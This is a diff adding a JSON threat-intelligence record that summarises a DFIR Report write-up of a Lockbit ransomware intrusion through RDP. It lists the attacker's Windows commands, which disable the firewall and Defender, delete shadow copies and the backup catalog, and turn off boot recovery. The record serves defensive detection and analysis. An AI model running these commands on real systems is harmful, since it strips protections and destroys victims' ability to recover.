@@ -1,0 +1,70 @@
+{
+ "id": "2020-06-10-dfir-report-lockbit-ransomware-why-you-no-spread",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Lockbit Ransomware, Why You No Spread?",
+ "url": "https://thedfirreport.com/2020/06/10/lockbit-ransomware-why-you-no-spread/",
+ "published": "2020-06-10",
+ "summary": "RDP brute forcing continues to be a favorite entry point for ransomware actors. In this past month we saw activity from the Lockbit ransomware family. Initial Access: RDP login from 165.231.142.36. Threat actor logged in, then switched accounts to a DA 15 minutes later. Action on Objectives: Unlike other actors we’ve seen in the lab […]",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh firewall set opmode disable",
+   "program": "netsh.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop security center",
+   "program": "net.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop WinDefend",
+   "program": "net.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "vssadmin delete shadows /all /quiet",
+   "program": "vssadmin.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic shadowcopy delete",
+   "program": "wmic.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bcdedit /set {default} bootstatuspolicy ignoreallfailures",
+   "program": "bcdedit.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bcdedit /set {default} recoveryenabled no",
+   "program": "bcdedit.exe",
+   "section": "Action on Objectives:"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wbadmin delete catalog -quiet",
+   "program": "wbadmin.exe",
+   "section": "Action on Objectives:"
+  }
+ ]
+}
